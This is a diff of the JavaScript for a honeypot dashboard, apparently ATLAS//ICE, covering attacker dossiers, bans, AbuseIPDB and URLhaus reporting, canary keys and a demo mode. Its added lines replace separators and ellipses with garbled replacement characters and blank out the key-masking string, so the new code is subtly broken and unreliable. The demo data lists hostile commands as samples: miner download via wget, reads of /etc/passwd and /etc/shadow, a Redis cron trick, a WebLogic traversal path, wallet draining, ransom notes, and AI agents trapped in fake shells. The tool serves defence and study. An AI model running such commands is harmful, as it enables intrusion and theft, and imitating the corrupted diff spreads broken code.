     <button type="button" class="x" id="dosX">Close</button></div>
     ${d.seenOnly&&!(d.real&&!d.gone)?`<p class="cm" style="margin:10px 0">${d.gone?'Its card is no longer kept, because ICE holds on to the most recent ones only. The timeline below comes from the event log.':(d.timeline||[]).length?'This IP never touched a trap: it only shows up in the feed, for example banned by CrowdSec on your real SSH. There is no trap data to show or to report.':'No data for this IP on this node.'}</p>`:''}
-    <div class="dstats"${d.seenOnly?' hidden':''}><div><strong>${d.tarpitSec?dur(d.tarpitSec):'–'}</strong>in the tarpit</div><div><strong>${it(d.logins)}</strong>login attempts</div><div><strong>${it(d.cmds)}</strong>commands</div>
+    <div class="dstats"${d.seenOnly?' hidden':''}><div><strong>${d.tarpitSec?dur(d.tarpitSec):'-'}</strong>in the tarpit</div><div><strong>${it(d.logins)}</strong>login attempts</div><div><strong>${it(d.cmds)}</strong>commands</div>
     <div><strong>${it((d.timeline||[]).length)}</strong>events</div><div><strong>${ago(d.first)}</strong>first seen</div><div><strong>${ago(d.last)}</strong>last seen</div></div>
-    <div class="dflags">${d.ban&&d.ban.active?`<span class="dflag red">Banned${d.ban.left?` · ${esc(d.ban.left)} left`:''}${d.ban.scenario?` · ${esc(d.ban.scenario)}`:''}</span>`:d.banned?'<span class="dflag red">Banned on every port</span>':''}${d.reported?`<span class="dflag gr">Reported to AbuseIPDB ${ago(d.reported)}${d.abuseScore?` · confidence ${d.abuseScore}%`:''}</span>`:''}
-    ${d.reached?`<span class="dflag yl">Got as far as ${esc(d.reached)}, one of the fake servers</span>`:''}${(d.human||[]).length?`<span class="dflag yl">Human: ${esc(d.human.join('; '))}</span>`:''}${d.family?`<span class="dflag pk">Family: ${esc(d.family.name)} · ${it(d.family.size)} attackers</span>`:''}${(d.tools||[]).map(t=>`<span class="dflag pk">Program: ${esc(t)}</span>`).join('')}${(d.tags||[]).filter(t=>t!==d.species).map(t=>`<span class="dflag">${esc(t)}</span>`).join('')}${d.client?`<span class="dflag">${esc(d.client)}</span>`:''}${d.scanner?`<span class="dflag">Research scanner: ${esc(d.scanner)}</span>`:''}</div>
+    <div class="dflags">${d.ban&&d.ban.active?`<span class="dflag red">Banned${d.ban.left?` � ${esc(d.ban.left)} left`:''}${d.ban.scenario?` � ${esc(d.ban.scenario)}`:''}</span>`:d.banned?'<span class="dflag red">Banned on every port</span>':''}${d.reported?`<span class="dflag gr">Reported to AbuseIPDB ${ago(d.reported)}${d.abuseScore?` � confidence ${d.abuseScore}%`:''}</span>`:''}
+    ${d.reached?`<span class="dflag yl">Got as far as ${esc(d.reached)}, one of the fake servers</span>`:''}${(d.human||[]).length?`<span class="dflag yl">Human: ${esc(d.human.join('; '))}</span>`:''}${d.family?`<span class="dflag pk">Family: ${esc(d.family.name)} � ${it(d.family.size)} attackers</span>`:''}${(d.tools||[]).map(t=>`<span class="dflag pk">Program: ${esc(t)}</span>`).join('')}${(d.tags||[]).filter(t=>t!==d.species).map(t=>`<span class="dflag">${esc(t)}</span>`).join('')}${d.client?`<span class="dflag">${esc(d.client)}</span>`:''}${d.scanner?`<span class="dflag">Research scanner: ${esc(d.scanner)}</span>`:''}</div>
     ${realDos(d.real,d.scanner)}
-    ${(d.intents||[]).length?`<p class="dgoal">What it was after: ${d.intents.map(x=>`<b>${esc(x)}</b>`).join(' · ')}</p>`:''}
+    ${(d.intents||[]).length?`<p class="dgoal">What it was after: ${d.intents.map(x=>`<b>${esc(x)}</b>`).join(' � ')}</p>`:''}
     <div class="dgrid">
       <section${d.real&&!(d.timeline||[]).length?' hidden':''}><h4>Timeline</h4><ul class="dtl">${(d.timeline||[]).map(x=>`<li><time datetime="${esc(x.t)}">${esc(new Date(x.t).toLocaleString('en-GB',{month:'short',day:'numeric',hour:'2-digit',minute:'2-digit'}))}</time><span>${esc(x.msg)}</span></li>`).join('')||'<li><span></span><span>Nothing recorded yet.</span></li>'}</ul></section>
       <section${d.seenOnly?' hidden':''}><h4>What it typed</h4><pre class="dterm" id="dosTerm">${(d.passwords||[]).map(p=>`<span class="pw">login ${esc(p)}</span>`).join('\n')}${(d.passwords||[]).length&&(d.commands||[]).length?'\n':''}${(d.commands||[]).map(c=>'$ '+esc(c)).join('\n')||((d.passwords||[]).length?'':d.tarpitSec?'(nothing: it stayed stuck in the tarpit)':'(nothing: it never reached the fake shell)')}</pre>
@@ -2249,11 +2258,11 @@ const drawDossier=d=>{
       <div class="noprint">${thrDos(d.thread)}</div>
       ${(d.markers||[]).length?`<h4 style="margin-top:10px">Script markers</h4><div class="tchips">${d.markers.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
       ${(d.payloads||[]).length?`<h4 style="margin-top:10px">Files dropped or run</h4><div class="tchips">${d.payloads.map(f=>`<span class="tchip">${esc(f)}</span>`).join('')}</div>`:''}
-      ${(d.samples||[]).length?`<h4 style="margin-top:10px">Files it wrote or sent</h4><div class="tchips">${d.samples.map(x=>`<span class="tchip" title="SHA-256 ${esc(x.sha256)}">${esc(x.path)} · ${x.size>=1024?(x.size/1024).toFixed(1)+' KB':x.size+' B'} · ${esc(x.sha256.slice(0,12))}…${x.hashOnly?' · not kept':''}</span>`).join('')}</div>`:''}
-      ${(d.urls||[]).length?`<h4 style="margin-top:10px">URLs it tried to download</h4><div class="tchips">${d.urls.map(u=>`<span class="tchip" style="overflow-wrap:anywhere">${esc(u)}${(d.urlInfo||[]).some(x=>x.url===u&&x.hidden)?' · decoded':''}</span>`).join('')}</div>`:''}
+      ${(d.samples||[]).length?`<h4 style="margin-top:10px">Files it wrote or sent</h4><div class="tchips">${d.samples.map(x=>`<span class="tchip" title="SHA-256 ${esc(x.sha256)}">${esc(x.path)} � ${x.size>=1024?(x.size/1024).toFixed(1)+' KB':x.size+' B'} � ${esc(x.sha256.slice(0,12))}.${x.hashOnly?' � not kept':''}</span>`).join('')}</div>`:''}
+      ${(d.urls||[]).length?`<h4 style="margin-top:10px">URLs it tried to download</h4><div class="tchips">${d.urls.map(u=>`<span class="tchip" style="overflow-wrap:anywhere">${esc(u)}${(d.urlInfo||[]).some(x=>x.url===u&&x.hidden)?' � decoded':''}</span>`).join('')}</div>`:''}
       ${(d.emails||[]).length?`<h4 style="margin-top:10px">Emails it left</h4><div class="tchips">${d.emails.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
       ${(d.galah||[]).length?`<h4 style="margin-top:10px">Asked the LLM honeypot</h4><div class="tchips">${d.galah.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
-      ${(d.gopot||[]).length?`<h4 style="margin-top:10px">go-pot tarpit${d.gopotHeld?` · held ${dur(d.gopotHeld)} on the longest`:''}</h4><div class="tchips">${d.gopot.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
+      ${(d.gopot||[]).length?`<h4 style="margin-top:10px">go-pot tarpit${d.gopotHeld?` � held ${dur(d.gopotHeld)} on the longest`:''}</h4><div class="tchips">${d.gopot.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
       ${d.family&&d.family.peers.length?`<h4 style="margin-top:10px">Same family</h4><div class="tchips">${d.family.peers.map(p=>`<button type="button" class="tchip" data-ip="${esc(p)}">${esc(p)}</button>`).join('')}</div>`:''}</section>
     </div>
     <div class="dabuse"${d.seenOnly?' hidden':''}><h4 style="margin:0 0 4px;font-size:14px;color:var(--dim)">Report</h4>
@@ -2268,14 +2277,14 @@ const drawDossier=d=>{
       <div class="dacts"><button type="button" id="dosUrlCheck" ${d.urlhausKey?'':'disabled'}>Check with URLhaus</button>
       <button type="button" id="dosUrlhaus" disabled>Report selected</button></div><p class="cm" id="dosUrlMsg" role="status"></p>`:''}
       <h5 class="rhead">Network provider</h5>
-      <p class="cm">${ab.org||ab.net?`${esc(ab.org||ab.net)}${ab.org&&ab.net&&ab.net!==ab.org?` (${esc(ab.net)})`:''}${ab.country?` · ${esc(ab.country)}`:''}${ab.kind?` · ${ab.kind==='hosting'?'hosting / cloud':'home or mobile access network'}`:''}`:'Owner not known yet.'}
+      <p class="cm">${ab.org||ab.net?`${esc(ab.org||ab.net)}${ab.org&&ab.net&&ab.net!==ab.org?` (${esc(ab.net)})`:''}${ab.country?` � ${esc(ab.country)}`:''}${ab.kind?` � ${ab.kind==='hosting'?'hosting / cloud':'home or mobile access network'}`:''}`:'Owner not known yet.'}
       ${ab.contact?`<br>Abuse mailbox: <b>${esc(ab.contact)}</b>`:''}</p>
       <div class="dacts"><button type="button" id="dosMail" ${ab.contact&&ab.mailBody?'':'disabled'}>Prepare report to provider</button>
       <button type="button" id="dosMailCopy" ${ab.mailBody?'':'disabled'}>Copy the report text</button></div>
       <div class="dacts" style="margin-top:10px"><button type="button" id="dosCopy">Copy as text</button><button type="button" id="dosPrint">Print / save as PDF</button></div>
       <div id="dosMsg" role="status">${ab.enabled?'The AbuseIPDB comment names no host of yours and quotes nothing the attacker typed. Nothing is sent without a click.':'Set ABUSEIPDB_KEY (sudo atlas-ice reconfigure) to report to AbuseIPDB from here.'}</div></div>
     <div class="dabuse"${d.real&&(d.real.own||d.real.allowed)?' hidden':''}><h4 style="margin:14px 0 4px;font-size:14px;color:var(--dim)">Ban</h4>
-      ${d.ban&&d.ban.active?`<p class="cm">Banned by ${esc(d.ban.scenario||'CrowdSec')}${d.ban.left?` · ${esc(d.ban.left)} left`:''}.</p>
+      ${d.ban&&d.ban.active?`<p class="cm">Banned by ${esc(d.ban.scenario||'CrowdSec')}${d.ban.left?` � ${esc(d.ban.left)} left`:''}.</p>
       <div class="dacts"><button type="button" id="dosUnban">Lift the ban</button></div>`
       :d.ban&&!d.ban.known?`<p class="cm">CrowdSec is not answering: the ban state cannot be read right now.</p>`:
       `<div class="dacts"><select id="dosDur" title="How long the ban lasts" aria-label="Ban duration"><option value="">default duration</option><option value="4h">4 hours</option><option value="24h">24 hours</option><option value="168h">7 days</option><option value="8760h">a year</option></select>
@@ -2300,20 +2309,20 @@ const setFill=d=>{
   for(const el of document.querySelectorAll('#setForm [data-k]')){const x=v[el.dataset.k]??'';if(el.type==='checkbox')el.checked=x==='true';else el.value=x}
   for(const box of document.querySelectorAll('#setForm [data-sec]')){const k=box.dataset.sec,on=!!sec[k];
     if(!box.firstChild)secRow(k);
-    const st=box.querySelector('.st');st.textContent=on?'● set':'○ not set';st.className='mono st '+(on?'on':'off');
+    const st=box.querySelector('.st');st.textContent=on?'? set':'	 not set';st.className='mono st '+(on?'on':'off');
     const inp=box.querySelector('input[type=password]');inp.value='';inp.placeholder=on?'paste to replace':'paste to set';
     const rm=box.querySelector('.rm');rm.checked=false;rm.parentElement.hidden=!on}
 };
 const setStatus=d=>{const m=$('setMsg');
   if(!d.available){m.textContent='Read-only: update ATLAS//ICE on the server to change settings here.';$('setSave').disabled=true;return}
   const busy=d.pending||d.state==='applying';$('setSave').disabled=busy;
-  if(busy){m.style.color='var(--yellow)';m.textContent='Applying… the services restart, this takes about a minute.';return}
+  if(busy){m.style.color='var(--yellow)';m.textContent='Applying. the services restart, this takes about a minute.';return}
   if(d.result==='error'){m.style.color='var(--red)';m.textContent='Not applied: '+(d.message||'error')}
-  else if(d.result==='ok'&&d.applied){m.style.color='var(--green)';m.textContent=(d.message||'Applied')+' · '+new Date(d.applied).toLocaleString('en-GB',{day:'numeric',month:'short',hour:'2-digit',minute:'2-digit'})}
+  else if(d.result==='ok'&&d.applied){m.style.color='var(--green)';m.textContent=(d.message||'Applied')+' � '+new Date(d.applied).toLocaleString('en-GB',{day:'numeric',month:'short',hour:'2-digit',minute:'2-digit'})}
   else m.textContent='';
 };
 const loadSet=async keep=>{let d;try{const r=await fetch('api/settings',{cache:'no-store'});if(!r.ok)throw 0;d=await r.json()}catch{
-    if(setOpen()){$('setMsg').textContent='Waiting for the dashboard to come back…';clearTimeout(setPoll);setPoll=setTimeout(()=>loadSet(true),3000)}return}
+    if(setOpen()){$('setMsg').textContent='Waiting for the dashboard to come back.';clearTimeout(setPoll);setPoll=setTimeout(()=>loadSet(true),3000)}return}
   if(!keep||!(d.pending||d.state==='applying'))setFill(d);
   setStatus(d);
   clearTimeout(setPoll);if(setOpen()&&(d.pending||d.state==='applying'))setPoll=setTimeout(()=>loadSet(true),3000)};
@@ -2326,7 +2335,7 @@ const saveSet=async()=>{
     if(x)out[k]=x;else if(box.querySelector('.rm').checked)out[k]=''}
   const m=$('setMsg');m.style.color='';
   if(!Object.keys(out).length){m.textContent='Nothing changed.';return}
-  $('setSave').disabled=true;m.textContent='Sending…';
+  $('setSave').disabled=true;m.textContent='Sending.';
   try{const r=await fetch('api/settings',{method:'POST',headers:{'content-type':'application/json','X-Atlas':'1'},body:JSON.stringify(out)});
     if(!r.ok){let e='failed';try{e=(await r.json()).error||e}catch{}throw new Error(e)}
     for(const i of document.querySelectorAll('#setForm input[type=password]'))i.value='';
@@ -2344,8 +2353,8 @@ const logOpen=()=>!$('logv').hidden;
 const logWhen=t=>new Date(t).toLocaleString('en-GB',{day:'numeric',month:'short',hour:'2-digit',minute:'2-digit',second:'2-digit'});
 const logRow=e=>{
   const [lab,cls]=evLabel(e),d=document.createElement('div');
-  if(e.ip)d.dataset.ip=e.ip;
-  d.innerHTML=`<span class="t">${esc(logWhen(e.t))}</span> <span class="${cls}">[${lab}]</span> <span class="ip">${esc(e.ip)}</span> ${esc(e.country)} · ${esc(e.msg)}`;
+  if(e.ip){d.dataset.ip=e.ip;d.setAttribute('role','button');d.tabIndex=0}
+  d.innerHTML=`<span class="t">${esc(logWhen(e.t))}</span> <span class="${cls}">[${lab}]</span> <span class="ip">${esc(e.ip)}</span> ${esc(e.country)} � ${esc(e.msg)}`;
   return d;
 };
 // the stage select can also filter our own actions: "k:report", "k:unban", "k:error"
@@ -2354,11 +2363,11 @@ const logFilter=()=>{const sv=$('logStage').value;
 const logMatches=e=>{const f=logFilter();
   return (!f.stage||+e.stage===f.stage)&&(!f.kind||e.kind===f.kind)&&(!f.day||(e.t||'').slice(0,10)===f.day)&&(!f.q||`${e.ip} ${e.msg} ${e.country}`.toLowerCase().includes(f.q.toLowerCase()))};
 const logCount=()=>{const n=$('logList').children.length,f=logFilter();
-  $('logInfo').textContent=n?`${n} event${n===1?'':'s'} shown${LOGNEXT?' · more below':''} · kept 90 days`:(f.q||f.stage||f.day?'Nothing matches.':'No events yet: the log starts with this version.')};
+  $('logInfo').textContent=n?`${n} event${n===1?'':'s'} shown${LOGNEXT?' � more below':''} � kept 90 days`:(f.q||f.stage||f.day?'Nothing matches.':'No events yet: the log starts with this version.')};
 const loadLog=async more=>{
   const my=++logReq,f=logFilter(),qs=new URLSearchParams({q:f.q,stage:f.stage,kind:f.kind,day:f.day,limit:'200'});
   if(more&&LOGNEXT)qs.set('cursor',LOGNEXT);
-  $('logInfo').textContent='Loading…';
+  $('logInfo').textContent='Loading.';
   let j;try{const r=await fetch('api/history?'+qs,{cache:'no-store'});if(!r.ok)throw 0;j=await r.json()}catch{if(my===logReq)$('logInfo').textContent='Could not load the log.';return}
   if(my!==logReq)return;
   const list=$('logList');if(!more)list.textContent='';
@@ -2416,10 +2425,10 @@ const dosBanDo=async also=>{
   const dur=($('dosDur')||{}).value||'',reason=(($('dosReason')||{}).value||'').trim();
   const m=$('dosBanMsg');
   if(!LIVE){m.textContent='Demo mode: nothing was sent.';return}
-  if(!await ask(also?'Report and ban?':'Ban this IP?',`<b>${esc(d.ip)}</b> will be blocked on every port for ${esc(DURS[dur]||'the configured duration')}${also?', and reported to AbuseIPDB':''}.${reason?` Reason: “${esc(reason)}”.`:''}`,also?'Report + ban':'Ban now',true))return;
-  m.textContent='Sending…';
+  if(!await ask(also?'Report and ban?':'Ban this IP?',`<b>${esc(d.ip)}</b> will be blocked on every port for ${esc(DURS[dur]||'the configured duration')}${also?', and reported to AbuseIPDB':''}.${reason?` Reason: "${esc(reason)}".`:''}`,also?'Report + ban':'Ban now',true))return;
+  m.textContent='Sending.';
   try{
-    if(also){try{await dosPost('api/report',{ip:d.ip})}catch(err){m.textContent='Report failed: '+err.message+' — banning anyway…'}}
+    if(also){try{await dosPost('api/report',{ip:d.ip})}catch(err){m.textContent='Report failed: '+err.message+' - banning anyway.'}}
     await dosPost('api/ban',{ip:d.ip,duration:dur,reason});
     m.textContent='Banned.';openDossier(d.ip)
   }catch(err){m.textContent='Not sent: '+err.message}
@@ -2429,7 +2438,7 @@ const dosUnbanDo=async()=>{
   const m=$('dosBanMsg');
   if(!LIVE){m.textContent='Demo mode: nothing was sent.';return}
   if(!await ask('Lift the ban?',`<b>${esc(d.ip)}</b> will be able to reach this server again.`,'Lift the ban'))return;
-  m.textContent='Sending…';
+  m.textContent='Sending.';
   try{await dosPost('api/unban',{ip:d.ip});m.textContent='Ban lifted.';openDossier(d.ip)}
   catch(err){m.textContent='Not sent: '+err.message}
 };
@@ -2449,7 +2458,7 @@ document.addEventListener('click',async e=>{
   if(e.target.id==='dosPrint')return print();
   if(e.target.id==='dosCopy'&&DOS){try{await navigator.clipboard.writeText(reportText(DOS));$('dosMsg').textContent='Copied.'}catch{$('dosMsg').textContent='Copy failed: select the text by hand.'}return}
   if(e.target.id==='dosRep'&&DOS){
-    const b=e.target;b.disabled=true;$('dosMsg').textContent='Sending…';
+    const b=e.target;b.disabled=true;$('dosMsg').textContent='Sending.';
     if(DOS.abuse&&DOS.abuse.demo){$('dosMsg').textContent='Demo mode: nothing was sent.';return}
     try{const r=await fetch('api/report',{method:'POST',headers:{'content-type':'application/json','X-Atlas':'1'},body:JSON.stringify({ip:DOS.ip})}),j=await r.json();
       if(!r.ok)throw new Error(j.error||'failed');$('dosMsg').textContent=`Reported. AbuseIPDB confidence for this address: ${j.score}%.`}
@@ -2468,13 +2477,13 @@ document.addEventListener('click',async e=>{
     const ip=DOS.ip,urls=urlPicked();
     if(!urls.length)return;
     if(!await ask('Report to URLhaus',`Send ${urls.length===1?'this address':`these ${urls.length} addresses`} to URLhaus (abuse.ch)? They become public.<br>${urls.map(u=>`<code style="overflow-wrap:anywhere">${esc(u)}</code>`).join('<br>')}`,'Send'))return;
-    b.disabled=true;$('dosUrlMsg').textContent='Sending to URLhaus…';
+    b.disabled=true;$('dosUrlMsg').textContent='Sending to URLhaus.';
     if(DOS.abuse&&DOS.abuse.demo){$('dosUrlMsg').textContent='Demo mode: nothing was sent.';return}
     try{const j=await dosPost('api/urlhaus',{ip,urls});urlFresh(ip,j,j.sent.length?`Sent ${j.sent.length}.${j.said?` URLhaus said: "${j.said}"`:''}`:'Nothing sent: URLhaus already lists it.')}
     catch(err){urlFresh(ip,err.data,'Not sent: '+err.message)}
     return}
   if(e.target.id==='dosUrlCheck'&&DOS){
-    const ip=DOS.ip;e.target.disabled=true;$('dosUrlMsg').textContent='Asking URLhaus…';
+    const ip=DOS.ip;e.target.disabled=true;$('dosUrlMsg').textContent='Asking URLhaus.';
     try{urlFresh(ip,await dosPost('api/urlhaus/check',{ip}),'Checked.')}
     catch(err){urlFresh(ip,err.data,'Not finished: '+err.message)}
     return}
@@ -2485,7 +2494,7 @@ document.addEventListener('click',async e=>{
 });
 document.addEventListener('keydown',e=>{
   if(e.key==='Escape'){if($('ask').open)return;if(!$('dos').hidden)closeDossier();else if(revOpen())closeRev();else if(setOpen())closeSet();else if(logOpen())closeLog()}
-  if((e.key==='Enter'||e.key===' ')&&e.target.matches&&e.target.matches('article[data-ip]')){e.preventDefault();openDossier(e.target.dataset.ip)}
+  if(e.key==='Enter'||e.key===' '){const t=e.target.closest&&e.target.closest('article[data-ip],[data-ip][role=button]');if(t){e.preventDefault();openDossier(t.dataset.ip)}}
 });
 
 /* ---------- stolen keys ---------- */
@@ -2495,7 +2504,7 @@ const canGap=s=>s<180?`${Math.max(0,Math.round(s))} s`:s<5400?`${Math.round(s/60
 const canIP=ip=>`<div class="canIP mono"><button type="button" data-ip="${esc(ip)}" title="Open the dossier">${esc(ip)}</button></div>`;
 const canURL=()=>CAN?new URL(CAN.path,location.href.split(/[?#]/)[0]).href:'';
 const canUseHTML=u=>`<div class="canUse">${u.ip?canIP(u.ip):''}
-  <p>${canT(u.at)}${u.country?` · ${esc(u.country)}`:''}${u.n>1?` · ${it(u.n)} tries`:''}${u.manual?' · added by hand':''}</p>
+  <p>${canT(u.at)}${u.country?` � ${esc(u.country)}`:''}${u.n>1?` � ${it(u.n)} tries`:''}${u.manual?' � added by hand':''}</p>
   <p>${u.kind==='exposed'?`Found published${u.where?`: <code>${esc(u.where)}</code>`:''}`:u.action?`Asked AWS for <code class="canAct">${esc(u.action)}</code>`:'Tried the key on AWS'}${u.agent?` with <code>${esc(u.agent)}</code>`:''}</p>
   <button type="button" class="canDel" data-can="${esc(u.id)}" aria-label="Remove this alert">Remove</button></div>`;
 const drawCanary=()=>{
@@ -2511,7 +2520,7 @@ const drawCanary=()=>{
     return`<article class="canCase${fresh?' canNew':''}"><div class="canTook">${took}</div><div class="canGap"><span>${t?`${canGap(us[0].at-t.at)}<br>later`:'?'}</span></div><div class="canUsed"><h3>${us[0].kind==='exposed'?'Found':us.length>1?`Used from ${new Set(us.map(u=>u.ip)).size} addresses`:'Used by'}</h3>${us.map(canUseHTML).join('')}</div></article>`}).join('')
     ||`<p class="small" style="margin:0">No alarm yet. ${c.takers?'The key is out there: the first who tries it shows up here.':'Nobody took the key so far.'}</p>`;
   canSeen=new Set(uses.map(u=>u.id));
-  $('canUrl').textContent=$('canShow').getAttribute('aria-pressed')==='true'?canURL():canURL().replace(/[^/]+$/,'•'.repeat(24));
+  $('canUrl').textContent=$('canShow').getAttribute('aria-pressed')==='true'?canURL():canURL().replace(/[^/]+$/,''.repeat(24));
   $('canTakers').textContent=c.takers?it(c.takers):'';
   $('canReads').innerHTML=(c.reads||[]).map(r=>`<li><button type="button" class="tchip" data-ip="${esc(r.ip)}">${esc(r.ip)}</button><code>${esc(r.file)}</code><span>${canT(r.at)}</span></li>`).join('')||'<li>Nobody yet.</li>';
 };
@@ -2522,7 +2531,7 @@ const loadCanary=async()=>{if(PUBLIC)return;
   try{const r=await fetch('api/canary',{cache:'no-store'});if(r.ok){CAN=await r.json();drawCanary()}}catch{}};
 const canPost=async(what,body,ok)=>{const m=$('canMsg');
   if(!LIVE){m.textContent='Demo mode: nothing was changed.';return false}
-  m.textContent='…';try{CAN=await dosPost('api/canary/'+what,body);drawCanary();m.textContent=ok;return true}catch(err){m.textContent='Not done: '+err.message;return false}};
+  m.textContent='.';try{CAN=await dosPost('api/canary/'+what,body);drawCanary();m.textContent=ok;return true}catch(err){m.textContent='Not done: '+err.message;return false}};
 $('canShow').addEventListener('click',e=>{const on=e.target.getAttribute('aria-pressed')!=='true';e.target.setAttribute('aria-pressed',on);e.target.textContent=on?'Hide':'Show';drawCanary()});
 $('canCopy').addEventListener('click',async()=>{try{await navigator.clipboard.writeText(canURL());$('canMsg').textContent='Address copied.'}catch{$('canMsg').textContent='Copy failed: press Show and select it by hand.'}});
 $('canRenew').addEventListener('click',async()=>{if(await ask('Make a new address?','The one in use stops working at once: tokens already made with it no longer reach this page, only your email.','Make a new one'))canPost('renew',{},'New address made.')});
@@ -2534,7 +2543,7 @@ const boot=()=>{
   if(seen||matchMedia('(prefers-reduced-motion:reduce)').matches)return;
   try{sessionStorage.setItem('atlas-boot','1')}catch{}
   const el=$('boot');el.hidden=false;
-  const L=[['ATLAS//ICE · intrusion countermeasures\n',''],['> loading ice.core ............... ','','[ OK ]','ok'],['> arming tarpit (quicksand) ...... ','','[ OK ]','ok'],
+  const L=[['ATLAS//ICE � intrusion countermeasures\n',''],['> loading ice.core ............... ','','[ OK ]','ok'],['> arming tarpit (quicksand) ...... ','','[ OK ]','ok'],
     ['> deploying decoys ............... ','','[ OK ]','ok'],['> waking the AI shell ............. ','','[ OK ]','ok'],['> syncing community blocklist .... ','','[ OK ]','ok'],
     ['> linking botnet nodes ........... ','','[ OK ]','ok'],['> scanning for intruders .......... ','','[ HOSTILES DETECTED ]','r'],['\n> welcome back, operator_','w']];
   let i=0,stop=false;const end=()=>{if(stop)return;stop=true;el.textContent='';el.classList.add('grid','gone');setTimeout(()=>el.hidden=true,450)};
@@ -2549,7 +2558,7 @@ boot();
 
 /* ---------- live o demo ---------- */
 const demo=()=>{
-  $('stat').textContent='Demo mode · no node connected';
+  $('stat').textContent='Demo mode � no node connected';
   drawHead();
   $('note').textContent='Simulated data generated in the page: install ATLAS//ICE on your server to see real traffic.';
   $('demoBox').hidden=false;
@@ -2557,7 +2566,7 @@ const demo=()=>{
   const W=[18,10,9,6,7,6,5,4,4,5],K=Object.keys(C);
   const pick=()=>{let r=Math.random()*W.reduce((a,b)=>a+b),i=0;while((r-=W[i])>0)i++;return K[i]};
   const ip=()=>`${[45,61,80,103,118,141,185,193,212][Math.random()*9|0]}.${Math.random()*255|0}.x.x`;
-  const MSG={1:['trapped in the fake SSH banner','broke free after 42 min','back for visit 3: quicksand, a line every 60s'],2:['tries login root / 123456','$ wget http://xx.xx.xx.xx/xmrig.sh','$ cat /etc/passwd','got into the fake shell','grabbed the bait /.env from a website','left a ransom note in Elasticsearch','is 300 junk pages deep in the maze','WordPress login admin / admin123 · answered one byte a second','router# /bin/busybox ECCHI','tried the Redis cron trick: CONFIG SET dir /var/spool/cron/','AI agent called server-shell cat /etc/shadow','tried to drain the wallet to 0x8f2a…','tried to drain the Bitcoin wallet (sendtoaddress bc1qthief9…)','tried a WebLogic exploit path (/console/css/%252e%252e%252fconsole.portal)','uploaded a Pulsar function (miner.py): code execution','AI agent followed the breadcrumb and checked in','AI agent is 30 steps deep in the token burner','is stealing the fake GPU (llama3.1:70b): write a convincing bank login email','used the AI key stolen from the bait .env','read /llms.txt, a file only AI agents look for'],3:['banned on every port']};
+  const MSG={1:['trapped in the fake SSH banner','broke free after 42 min','back for visit 3: quicksand, a line every 60s'],2:['tries login root / 123456','$ wget http://xx.xx.xx.xx/xmrig.sh','$ cat /etc/passwd','got into the fake shell','grabbed the bait /.env from a website','left a ransom note in Elasticsearch','is 300 junk pages deep in the maze','WordPress login admin / admin123 � answered one byte a second','router# /bin/busybox ECCHI','tried the Redis cron trick: CONFIG SET dir /var/spool/cron/','AI agent called server-shell cat /etc/shadow','tried to drain the wallet to 0x8f2a.','tried to drain the Bitcoin wallet (sendtoaddress bc1qthief9.)','tried a WebLogic exploit path (/console/css/%252e%252e%252fconsole.portal)','uploaded a Pulsar function (miner.py): code execution','AI agent followed the breadcrumb and checked in','AI agent is 30 steps deep in the token burner','is stealing the fake GPU (llama3.1:70b): write a convincing bank login email','used the AI key stolen from the bait .env','read /llms.txt, a file only AI agents look for'],3:['banned on every port']};
   const mk=(e={})=>{const st=Math.min(3,Math.max(1,+e.stage||1)),cc=C[e.country]?e.country:pick();return{stage:st,ip:e.ip||ip(),cc,country:C[cc][0],lat:C[cc][1],lon:C[cc][2],msg:e.msg||MSG[st][Math.random()*MSG[st].length|0],kind:e.kind}};
   for(let i=0;i<600;i++){const e=mk({stage:Math.random()<.62?1:Math.random()<.55?2:3});S.stages[e.stage-1]++;const c=S.countries[e.cc]||(S.countries[e.cc]={name:e.country,n:0});c.n++;if(e.stage===1)S.seconds+=900+Math.random()*4000;if(e.stage===2&&Math.random()<.4)S.ai++;if(e.stage===3)S.bans++}
   S.now=17;draw();
@@ -2588,7 +2597,7 @@ const demo=()=>{
     raider:T0('Tiny Vector Raider #903','Vector Raider','rare','USA','3.94.x.x',0,0,4,[],['GET /collections','POST /collections/hr_reviews/points/scroll'],3),
     agent:T0('Chrome Rogue Agent #604','Rogue Agent','legendary','USA','34.141.x.x',0,0,9,[],['server-shell cat /etc/shadow','secrets-vault aws/backups','wire-transfer IT60X... 9900'],2),
     ransom:T0('Greedy Ransomer #155','Ransomer','epic','Hong Kong','103.152.x.x',0,0,4,[],['DELETE /customers','PUT /read_me/_doc/1'],1),
-    heist:T0('Shiny Heist Crew #840','Heist Crew','epic','Singapore','128.199.x.x',0,0,3,[],['eth_accounts','eth_sendTransaction 0x8f2a…'],3),
+    heist:T0('Shiny Heist Crew #840','Heist Crew','epic','Singapore','128.199.x.x',0,0,3,[],['eth_accounts','eth_sendTransaction 0x8f2a.'],3),
     secrets:T0('Nervous Secret Hunter #322','Secret Hunter','rare','France','51.15.x.x',0,0,3,[],['GET /.env','GET /.git/config','GET /wp-config.php.bak'],4),
     crawler:T0('Hungry Maze Crawler #077','Maze Crawler','uncommon','Ireland','52.31.x.x',0,0,0,[],['4,120 junk pages read'],2),
     hammer:T0('Noisy Login Hammer #519','Login Hammer','common','Ukraine','91.92.x.x',0,48,0,['admin / admin123','admin / P@ssw0rd'],[],5),
@@ -2606,7 +2615,7 @@ const demo=()=>{
   WALLS={current:{week:'2026-W50',totalPasswords:1284,totalCommands:377,passwords:[['123456',412],['admin',301],['root',288],['password',190],['12345678',96],['qwerty',71],['raspberry',40],['ubuntu',33]].map(([k,n])=>({k,n})),
     patient:{name:'Patient Tarpit Sleeper #088',country:'USA',ip:'45.22.x.x',sec:22440},creative:'echo "pls dont delete" > /root/README_IMPORTANT.txt && cat /root/README_IMPORTANT.txt',
     commands:[['uname -a',181],['nproc',97],['cat /proc/cpuinfo',63],['wget http://[link]/x.sh',41],['history -c',12]].map(([k,n])=>({k,n})),species:[['Door Knocker',210],['Recon Drone',44],['Crypto Miner',12]].map(([k,n])=>({k,n})),
-    ransoms:[{where:'Elasticsearch',country:'Hong Kong',t:new Date(now-36e5*5).toISOString(),note:'All your data is backed up. You must pay 0.0058 BTC to bc1q7x… In 48 hours your data will be publicly disclosed and deleted. Contact [email]'},{where:'Redis',country:'Netherlands',t:new Date(now-864e5*2).toISOString(),note:'Your DB has been backed up to our servers. To recover send 0.01 BTC and your DB code by email.'}],
